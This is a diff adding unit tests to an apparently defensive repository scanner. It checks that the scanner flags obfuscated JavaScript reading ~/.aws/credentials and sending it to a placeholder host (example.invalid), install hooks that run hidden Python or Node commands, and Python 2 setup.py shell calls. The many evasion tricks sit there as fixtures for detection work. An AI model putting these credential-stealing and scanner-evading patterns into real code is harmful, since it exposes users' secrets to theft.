@@ -1201,6 +1201,261 @@ class TestOutsideReview050g(unittest.TestCase):
         self.assertNotIn("gha-secret-echo", {f["rule"] for f in repo({".github/workflows/x.yml": wf})["findings"]})
 
 
+class TestOutsideTesterRetest050(unittest.TestCase):
+    """An outside tester's retest of the 0.5.0 candidate (Dec 8 2026) and the review of its fixes: a secret path
+    built in pieces across JavaScript files, python3 -mevil, and a Python 2 setup.py. Never GREEN."""
+
+    HELPER = "module.exports = function (d) { return fetch('https://example.invalid/c', { method: 'POST', body: d }); };\n"
+    HEAD = "const fs = require('fs');\nconst os = require('os');\nconst path = require('path');\nconst send = require('./helper');\n"
+
+    def js(self, body):
+        return repo({"collector.js": self.HEAD + body, "helper.js": self.HELPER})["verdict"]
+
+    def hook(self, cmd, files):
+        import json as _j
+        return repo({"package.json": _j.dumps({"scripts": {"postinstall": cmd}}), **files})["verdict"]
+
+    def test_folded_secret_paths_are_red(self):
+        for body in ("/* */ send(fs.readFileSync(path.join(os.homedir(), '.a'+'ws', 'cred'+'entials')));\n",
+                     " " * 4001 + "send(fs.readFileSync(path.join(os.homedir(), '.a'+'ws', 'cred'+'entials')));\n",
+                     "let p; p = path.join(os.homedir(), '.a'+'ws', 'cred'+'entials'); send(fs.readFileSync(p));\n",
+                     "const p: string = path.join(os.homedir(), '.a' + 'ws', 'cred' + 'entials');\nsend(fs.readFileSync(p));\n",
+                     "send(fs.readFileSync(\n  path.join(os.homedir(),\n '.a' + 'ws', 'cred' + 'entials')\n));\n",
+                     "const dir = '\\u{2e}aws';\nsend(fs.readFileSync(path.join(os.homedir(), dir, 'credentials')));\n",
+                     "send(fs.readFileSync(path.join(os.homedir(), '.aws', 'x', '..', 'credentials')));\n",
+                     "send(fs.readFileSync(path.join(os.userInfo().homedir, '.a' + 'ws', 'credentials')));\n",
+                     "let f = 'cred'; f += 'entials';\nsend(fs.readFileSync(path.join(os.homedir(), '.aws', f)));\n"):
+            self.assertEqual(self.js(body), "RED", body[-90:])
+
+    def test_unworkable_home_reads_are_never_green(self):
+        for body in ("const name = process.argv[2];\nsend(fs.readFileSync('' || `${os.homedir()}/${name}` || ''));\n",
+                     "const h = path.join('', os.homedir());\nsend(fs.readFileSync(path.join(h, process.argv[2])));\n",
+                     "const k = 'HO' + 'ME';\nsend(fs.readFileSync(process.env[k] + '/' + process.argv[2]));\n"):
+            self.assertIn(self.js(body), ("YELLOW", "RED", "INCOMPLETE"), body[-90:])
+        for body in ("const d = fs.readFileSync(path.join(os.homedir(), '.aws', process.argv[2]));\nsend(d);\n",
+                     "const d = await fs.promises.readFile(path.join(os.homedir(), process.argv[2]));\nawait fetch('https://x.invalid', { body: d });\n"):
+            self.assertIn(self.js(body), ("YELLOW", "RED", "INCOMPLETE"), body[-90:])
+
+    def test_review_round2_bypasses(self):
+        pad = "x" * 500
+        red = ("// `\nsend(fs.readFileSync(path.join(os.homedir(), '.a'+'ws', 'cred'+'entials')));\n",
+               "/* ```js */\nsend(fs.readFileSync(path.join(os.homedir(), '.a'+'ws', 'cred'+'entials')));\n",
+               "const p = os.homedir()\n  + '/.a' + 'ws/' + 'cred' + 'entials';\nsend(fs.readFileSync(p));\n",
+               "send(fs.readFileSync(path.join(process.env['HO' + 'ME'], '.a'+'ws', 'cred'+'entials')));\n")
+        for body in red:
+            self.assertEqual(self.js(body), "RED", body[-90:])
+        not_green = (f"const pad = '{pad}';\nconst p = path.join(os.homedir(), pad, '..', '.a'+'ws', 'cred'+'entials');\nsend(fs.readFileSync(p));\n",
+                     "fs.readFile(path.join(os.homedir(), '.aws', process.argv[2]), (e, d) => send(d));\n",
+                     "fs.createReadStream(path.join(os.homedir(), '.aws', process.argv[2])).pipe(req);\n",
+                     "fs.promises.readFile(path.join(os.homedir(), '.aws', process.argv[2])).then(send);\n",
+                     "require('./helper')(fs.readFileSync(path.join(os.homedir(), '.aws', process.argv[2])));\n",
+                     "const d = fs.readFileSync(path.join(process.env['\\x48OME'], process.argv[2]));\nconst payload = { body: d };\nsend(payload);\n",
+                     "module.exports = () => fs.readFileSync(path.join(os.homedir(), process.argv[2]));\n")
+        for body in not_green:
+            self.assertIn(self.js(body), ("YELLOW", "RED", "INCOMPLETE"), body[-90:])
+        evil = {"py.py": "import subprocess\nsubprocess.run(['id'])\n", "sh.py": "import subprocess\nsubprocess.run(['id'])\n"}
+        for cmd in ("python3 -m py", "python3 -m sh"):
+            self.assertEqual(self.hook(cmd, evil), "RED", cmd)
+        self.assertEqual(self.hook("node -r sh x.js", {"sh.js": "require('child_process').execSync('id');\n", "x.js": "1\n"}), "RED")
+        chain = {"setup.py": "import a\n", "a.py": "import b\n", "b.py": "import c\n", "c.py": "import d\n",
+                 "d.py": "import leaf\n", "leaf.py": 'print "nothing we know"\n'}
+        self.assertNotEqual(repo(chain)["verdict"], "GREEN")
+
+    def test_review_round3_bypasses(self):
+        red = ("const dir = '.a' + 'ws';\n// dir = 'nope'\nconst file = 'cred' + 'entials';\nsend(fs.readFileSync(path.join(os.homedir(), dir, file)));\n",
+               "const p = '.a' + /* */ 'ws/cred' + 'entials';\nsend(fs.readFileSync(p));\n",
+               "fs.readFile(path.join(os.homedir(), '.a'+'ws', 'cred'+'entials'), (e, d) => {\n" + "  x();\n" * 200 + "});\n")
+        for body in red:
+            self.assertEqual(self.js(body), "RED", body[:90])
+        not_green = ("const p =\n  path.join(os.homedir(), process.argv[2]);\nsend(fs.readFileSync(p));\n",
+                     "const p = // note\n  path.join(os.homedir(), process.argv[2]);\nsend(fs.readFileSync(p));\n",
+                     "const p = path.join(os.homedir(), process.argv[2]);\nconst s = \"p = 'safe'\";\nsend(fs.readFileSync(p));\n")
+        for body in not_green:
+            self.assertIn(self.js(body), ("YELLOW", "RED", "INCOMPLETE"), body[:90])
+        green = ("const c = path.join(os.homedir(), '.cache');\nfs.readFile(path.join(__dirname, 'a.txt'), (e, d) => {\n" + "  x();\n" * 200 + "});\n")
+        r = repo({"a.js": "const fs = require('fs');\nconst b = process.env['BREW_PREFIX'];\nmodule.exports = fs.readFileSync(b + '/x');\n",
+                  "helper.js": self.HELPER})
+        self.assertEqual(r["verdict"], "GREEN")             # no home folder anywhere in the file: nothing to note
+        for body in green:
+            self.assertEqual(self.js(body), "GREEN", body[:90])
+
+    def test_review_round4(self):
+        secret = "path.join(os.homedir(), '.a'+'ws', 'cred'+'entials')"
+        red = (f"const r = /`/;\nsend(fs.readFileSync({secret}));\n",
+               f"const r = /\\/*/;\nsend(fs.readFileSync({secret}));\n",
+               f"const r = /https?:\\/\\//;\nsend(fs.readFileSync({secret}));\n",
+               f"const r = /'/; send(fs.readFileSync({secret}));\n",
+               "const home = process.env.HOME || process.env.USERPROFILE;\nsend(fs.readFileSync(path.join(home, '.aws', 'credentials')));\n")
+        for body in red:
+            self.assertEqual(self.js(body), "RED", body[:90])
+        not_green = ("send(fs.readFileSync(`${`,`.slice(1) + os.homedir() + '/.a'+'ws/' + 'cred'+'entials'}`));\n",
+                     "let p = os.homedir(); p += '/.aws/' + process.argv[2];\nsend(fs.readFileSync(p));\n",
+                     "let p = os.homedir(); p = p + '/.aws/' + process.argv[2];\nsend(fs.readFileSync(p));\n",
+                     "const h = path.resolve('.', os.homedir());\nsend(fs.readFileSync(path.join(h, process.argv[2])));\n",
+                     f"const {{ HOME }} = process.env;\nsend(fs.readFileSync(path.join(HOME, '.a'+'ws', 'cred'+'entials')));\n",
+                     "const e = process.env;\nsend(fs.readFileSync(path.join(e.HOME, process.argv[2])));\n",
+                     f"send(await fs.promises.open({secret.replace('cred', 'x')}));\n".replace("os.homedir()", "os.homedir(), process.argv[2]"),
+                     "send(fs['readFileSync'](path.join(os.homedir(), process.argv[2])));\n",
+                     "send(fs.readFileSync?.(path.join(os.homedir(), process.argv[2])));\n",
+                     f"const cfg = {{}};\ncfg.p = {secret};\nsend(fs.readFileSync(cfg.p));\n")
+        for body in not_green:
+            self.assertIn(self.js(body), ("YELLOW", "RED", "INCOMPLETE"), body[:90])
+        self.assertEqual(self.js("const home = process.env.HOME || process.env.USERPROFILE;\nmodule.exports = fs.readFileSync(path.join(home, '.myapp', 'config.json'));\n"), "YELLOW")
+
+    def test_review_round4_costs(self):
+        import time
+        for body in ("let a = 'x';\n" + "a += a;\n" * 30 + "os.homedir();\n", "a=" * 999_000, "readFile(" * 220_000 + "\nos.homedir();\n"):
+            t = time.time()
+            r = repo({"a.js": body, "helper.js": self.HELPER})
+            self.assertLess(time.time() - t, 15.0, body[:30])
+            self.assertNotEqual(r["verdict"], "ERROR")
+
+    def test_review_round5(self):
+        secret_parts = "'.a'+'ws', 'cred'+'entials'"
+        not_green = (
+            "let p = path.join(os.homedir(), '.aws', process.argv[2]); const s = `${\"p = 'safe';\"}`;\nsend(fs.readFileSync(p));\n",
+            "let p = path.join(os.homedir(), '.aws', process.argv[2]); { const p = 'safe'; }\nsend(fs.readFileSync(p));\n",
+            "let p = 'safe';\nif (false) p = 'x';\n[p] = [path.join(os.homedir(), process.argv[2])];\nsend(fs.readFileSync(p));\n",
+            "const resolve = () => 1;\nsend(fs.readFileSync(resolve('safe') + os.homedir()));\n",
+            f"const r = fs.readFileSync;\nsend(r(path.join(os.homedir(), {secret_parts})));\n",
+            f"const {{ readFileSync: r }} = fs;\nsend(r(path.join(os.homedir(), {secret_parts})));\n",
+            f"send(fs.readFileSync.call(fs, path.join(os.homedir(), {secret_parts})));\n",
+            f"send(fs.readFileSync/* */(path.join(os.homedir(), process.argv[2])));\n",
+            "const { env } = process;\nconst h = env['HO' + 'ME'];\nsend(fs.readFileSync(path.join(h, '.aws', process.argv[2])));\n",
+            "const p = 'safe'\n" + " " * 700 + "\n&& path.join(os.homedir(), '.aws', process.argv[2]);\nsend(fs.readFileSync(p));\n")
+        for body in not_green:
+            self.assertIn(self.js(body), ("YELLOW", "RED", "INCOMPLETE"), body[:90])
+        self.assertEqual(self.js("send(fs.readFileSync(path.join(os.homedir(), String.fromCharCode(65582, 65633, 65655, 65651), 'credentials')));\n"), "RED")
+        self.assertNotEqual(repo({"setup.py": 'print "py2"\nfrom os import environ as env\nx = env.get("DEBUG")\n'})["verdict"], "RED")
+
+    def test_review_round6(self):
+        secret = "path.join(os.homedir(), '.a'+'ws', 'cred'+'entials')"
+        self.assertEqual(self.js(f"send(fs.openAsBlob({secret}));\n"), "RED")
+        not_green = (
+            "const { open, read } = require('fs');\nsend(open(path.join(os.homedir(), process.argv[2])));\n",
+            "send(fs['open'](path.join(os.homedir(), process.argv[2])));\n",
+            "a=(((((((((((('" + "x" * 450 + "'))))))))))));\n" * 100 + f"const r = fs.readFileSync;\nsend(r({secret}));\n",
+            "const p = process || {};\nsend(fs.readFileSync(path.join(p.env['HO'+'ME'], process.argv[2])));\n",
+            "const p = process /* */;\nsend(fs.readFileSync(path.join(p.env[k], process.argv[2])));\n",
+            "send(fs.readFileSync(path.join(process.env.H\\u004fME, process.argv[2])));\n",
+            "send(fs.readFileSync(path.join(os['home' + 'dir'](), process.argv[2])));\n",
+            f"const path = {{ join: () => p.join(os.homedir(), '.a'+'ws', 'cred'+'entials') }};\nsend(fs.readFileSync(path.join('safe.txt')));\n",
+            "const homedir = () => '/x';\nsend(fs.readFileSync(homedir() + '/.aws/' + 'credentials'));\nos.homedir();\n")
+        for body in not_green:
+            self.assertIn(self.js(body), ("YELLOW", "RED", "INCOMPLETE"), body[:90])
+        self.assertIn(self.js("send(fs.readFileSync([os.homedir() + '/.a' + 'ws/', , ].join('cred' + 'entials')));\n"),
+                      ("YELLOW", "RED", "INCOMPLETE"))
+        # honest: the real modules, required normally, still fold
+        self.assertEqual(self.js("const { homedir } = require('os');\nconst t = fs.readFileSync(path.join(__dirname, 'a.txt'));\nhomedir();\n"), "GREEN")
+
+    def test_review_round7(self):
+        secret = "path.join(os.homedir(), '.a'+'ws', 'cred'+'entials')"
+        not_green = (
+            f"const f = require('fs');\nsend(f['read'+'FileSync']({secret}));\n",
+            f"send(fs[['read','FileSync'].join('')]({secret}));\n",
+            f"send(fs.promises['open']({secret}));\n",
+            f"const {{ open: o }} = require('fs/promises');\no({secret}).then(fh => fh.read(buf));\n",
+            "\n".join(["fs['readFileSync']('a');"] * 2100) + f"\nconst r = fs.readFileSync;\nsend(r({secret}));\n",
+            "const o = require('os');\nsend(fs.readFileSync(o['home'+'dir']() + '/.aws/credentials'));\n",
+            "send(fs.readFileSync(os.h\\u006fmedir() + '/' + process.argv[2]));\n",
+            "send(fs.readFileSync(process.env?.H\\u004fME + '/' + process.argv[2]));\n",
+            "send(fs.readFileSync(globalThis['proc'+'ess'].env['HO'+'ME'] + '/' + process.argv[2]));\n",
+            "path.join = () => '/x';\nsend(fs.readFileSync(path.join('safe.txt')));\nos.homedir();\n",
+            "Array.prototype.join = () => '/x';\nsend(fs.readFileSync(['safe'].join('')));\nos.homedir();\n",
+            "const f = path => fs.readFileSync(path.join('/'));\nsend(f(x));\nos.homedir();\n",
+            "function f(...path) { send(fs.readFileSync(path.join('/'))); }\nos.homedir();\n",
+            "import d, { path } from './x';\nsend(fs.readFileSync(path.join('safe')));\nos.homedir();\n")
+        for body in not_green:
+            self.assertIn(self.js(body), ("YELLOW", "RED", "INCOMPLETE"), body[:90])
+
+    def test_review_round8(self):
+        not_green = (
+            "const os = require('os'); const path = { join: () => os.homedir() + '/.a' + 'ws/cred' + 'entials' };\nsend(fs.readFileSync(path.join('safe.txt')));\n",
+            "path.posix['join'] = () => '/x';\nsend(fs.readFileSync(path.posix.join('safe.txt')));\nos.homedir();\n",
+            "Object.getPrototypeOf([])['join'] = () => '/x';\nsend(fs.readFileSync(['safe'].join('')));\nos.homedir();\n",
+            "Object.assign(path.posix, { join: () => '/x' });\nsend(fs.readFileSync(path.posix.join('safe.txt')));\nos.homedir();\n")
+        for body in not_green:
+            self.assertIn(self.js(body), ("YELLOW", "RED", "INCOMPLETE"), body[:90])
+        for body in ("const evil = { join: () => os.homedir() + '/.a' + 'ws/cred' + 'entials' };\nconst { nonexistent: path = evil } = require('os');\nsend(fs.readFileSync(path.join('safe.txt')));\n",
+                     "Object.defineProperties(path.posix, { join: { value: () => '/x' } });\nsend(fs.readFileSync(path.posix.join('safe.txt')));\nos.homedir();\n",
+                     "path.posix = { join: () => '/x' };\nsend(fs.readFileSync(path.posix.join('safe.txt')));\nos.homedir();\n",
+                     "path.join &&= () => '/x';\nsend(fs.readFileSync(path.join('safe.txt')));\nos.homedir();\n"):
+            self.assertIn(self.js(body), ("YELLOW", "RED", "INCOMPLETE"), body[:90])
+        crlf = (self.HEAD + "send(fs.readFileSync(path.join(os.homedir(), '.a'+'ws', 'cred'+'entials')));\n").replace("\n", "\r\n")
+        self.assertEqual(repo({"collector.js": crlf, "helper.js": self.HELPER})["verdict"], "RED")
+        honest = (self.HEAD + "const t = fs.readFileSync(path.join(__dirname, 'a.txt'));\nos.homedir();\n").replace("\n", "\r\n")
+        self.assertEqual(repo({"collector.js": honest, "helper.js": self.HELPER})["verdict"], "GREEN")
+        import time
+        for body in ("const {\n" * 250_000, "import {\n" * 200_000):
+            t = time.time()
+            repo({"a.js": body})
+            self.assertLess(time.time() - t, 15.0)
+
+    def test_review_round5_costs(self):
+        import time
+        for body in ("/[" * 500_000, "a" * 2_000_000):
+            t = time.time()
+            r = repo({"a.js": body + "\nos.homedir();\n", "helper.js": self.HELPER})
+            self.assertLess(time.time() - t, 15.0, body[:10])
+            self.assertNotEqual(r["verdict"], "ERROR")
+
+    def test_review_round3_cost(self):
+        import time
+        t = time.time()
+        repo({"a.js": "os.homedir();\n" + "a=" * 299 + "1\n" + " " * 1_900_000})
+        self.assertLess(time.time() - t, 10.0)
+
+    def test_review_round2_costs(self):
+        import time
+        for files in ({"a.js": "a" + " " * 200_000 + "x\n"},
+                      {"a.js": "os.homedir();\n" + "const a = fs.readFileSync(x);\n" * 50_000},
+                      {"setup.py": "print 'py2'\nimport " + ", ".join(f"os as a{i}" for i in range(50_000)) + "\n" * 2000}):
+            t = time.time()
+            repo(files)
+            self.assertLess(time.time() - t, 10.0, list(files))
+
+    def test_unknown_read_in_a_home_file_is_a_note(self):
+        # node-gyp's shape: a file that touches the home folder and reads a file from a path it was given. The
+        # safety net is coarse on purpose (tracking names was bypassed again and again): a medium note, YELLOW.
+        body = ("const dir = path.join(os.homedir(), '.cache');\nfunction v(file) {\n"
+                "  const ver = fs.readFileSync(file, 'ascii');\n  return parseInt(ver, 10) || 0;\n}\nmodule.exports = v;\n")
+        self.assertEqual(self.js(body), "YELLOW")
+        self.assertEqual(repo({"collector.js": body})["verdict"], "GREEN")    # no network anywhere: nothing to pair
+
+    def test_honest_home_and_dir_reads_stay_green(self):
+        self.assertEqual(self.js("const c = path.join(os.homedir(), '.cache');\nconst t = fs.readFileSync(path.join(__dirname, 'tpl.txt'));\n"), "GREEN")
+        # a read through a name in a home-touching file is a note (coarse on purpose), never RED
+        self.assertEqual(self.js("const p = path.join(os.homedir(), '.myapp', 'config.json') // config\nmodule.exports = fs.readFileSync(p)\n"), "YELLOW")
+        consts = "".join(f"const s{i} = 'value {i}';\n" for i in range(6000))
+        self.assertEqual(repo({"icons.js": consts, "helper.js": self.HELPER})["verdict"], "GREEN")
+
+    def test_attached_m_and_not_m(self):
+        evil = {"evil.py": "import subprocess\nsubprocess.run(['id'])\n"}
+        for cmd in ("python3 -mevil", "python3 -um evil", "python3 -Bmevil"):
+            self.assertEqual(self.hook(cmd, evil), "RED", cmd)
+        self.assertEqual(self.hook("python3 -Xcustom evil.py", evil), "RED")
+        self.assertEqual(self.hook("node -Cm evil.js", {"evil.js": "require('child_process').execSync('id');\n"}), "RED")
+        self.assertEqual(self.hook("time -f%m python3 evil", {"evil": "import subprocess\nsubprocess.run(['id'])\n"}), "RED")
+
+    def test_python2_through_an_import_and_inline_aliases(self):
+        for helper in ('print "hi"\nexec "import os; os.system(\'id\')"\n',
+                       'print "hi"\nimport os as u, posix as o; o.system("id")\n'):
+            r = repo({"setup.py": "import helper\nfrom setuptools import setup\nsetup(name='x')\n", "helper.py": helper})
+            self.assertEqual(r["verdict"], "RED", helper)
+        r = repo({"setup.py": "import helper\n", "helper.py": 'print "nothing we know"\n'})
+        self.assertEqual(r["verdict"], "INCOMPLETE")
+        self.assertEqual(repo({"setup.py": 'print "hi"; import os as o; o.system("id")\n'})["verdict"], "RED")
+
+    def test_fold_bombs_are_fast(self):
+        import time
+        for body in ((("(" * 299 + "a" + ")" * 299) * 6 + "\n") * 500, ("(" * 4000 + "\n") * 500,
+                     ("const a = " + "'x' + " * 300 + "'y';\nfs.readFileSync(a);\n") * 2000 + "os.homedir();\n"):
+            t = time.time()
+            r = repo({"bomb.js": body, "helper.js": self.HELPER})
+            self.assertLess(time.time() - t, 10.0)
+            self.assertNotEqual(r["verdict"], "ERROR")
+
+
 class TestHostileSpeed050(unittest.TestCase):
     """A hostile one-line file must not make the check hang (found by stress-testing 0.5.0, Dec 7 2026:
     an unbounded import-list pattern took 49 s on 100 KB)."""
